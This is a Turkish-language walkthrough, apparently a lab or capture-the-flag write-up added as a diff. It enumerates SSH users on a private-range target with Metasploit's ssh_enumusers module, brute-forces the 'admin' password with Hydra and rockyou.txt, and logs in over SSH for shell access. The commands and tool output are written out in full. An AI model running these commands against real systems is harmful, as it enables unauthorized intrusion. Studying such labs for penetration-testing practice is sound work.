@@ -1,0 +1,43 @@
+İlk aşamada, SSH servisi için kaba kuvvet (brute-force) saldırısı ile kullanıcı adı ve parola tespiti yapacağız.
+
+Terminale msfconsole yazarak Metasploit'i başlatıyoruz. search ssh komutu ile SSH kullanıcı adlarını tespit etmeye yarayan tarama modülünü buluyoruz:
+
+use auxiliary/scanner/ssh/ssh_enumusers
+
+
+Bu modülü seçtikten sonra show options ile yapılandırma ayarlarına bakıyoruz. Hedef IP adresini ve kullanılacak kelime listesini (wordlist) şu şekilde ayarlıyoruz:
+
+    set RHOSTS <hedef_ip>
+
+    set USER_FILE /usr/share/wordlists/metasploit/default_users_for_services_unhash.txt
+
+Gerekli parametreleri tanımladıktan sonra run komutu ile taramayı başlatıyoruz ve sistem kısa sürede admin kullanıcısını tespit ediyor:
+
+
+[*] 192.168.1.72:22 - SSH - Using malformed packet technique
+[*] 192.168.1.72:22 - SSH - Checking for false positives
+[*] 192.168.1.72:22 - SSH - Starting scan
+[+] 192.168.1.72:22 - SSH - User 'admin' found
+
+Kullanıcı adını tespit ettikten sonra, parolayı bulmak için Hydra aracıyla kaba kuvvet saldırısı başlatıyoruz. Terminale şu komutu giriyoruz
+
+
+hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://<hedef_ip>
+
+Komutu çalıştırdıktan kısa bir süre sonra sonuç ekrana yansıyor:
+
+[22][ssh] host: 192.168.1.72   login: admin   password: metallica
+1 of 1 target successfully completed, 1 valid password found
+
+Parolanın metallica olduğunu öğrendikten sonra, ssh admin@<hedef_ip> komutuyla hedefe bağlanıyor ve sorulduğunda parolayı girerek sisteme giriş yapıyoruz.
+
+
+Sonuç Özeti
+
+İlk olarak Metasploit ile SSH kullanıcı adını brute-force yöntemiyle tespit ettik. Bulduğumuz kullanıcı adı üzerinden Hydra ile parola taraması gerçekleştirdik.
+Son aşamada ise elde ettiğimiz bu kimlik bilgileriyle SSH üzerinden hedefe bağlanarak shell erişimi sağladık.
+
+
+
+
+
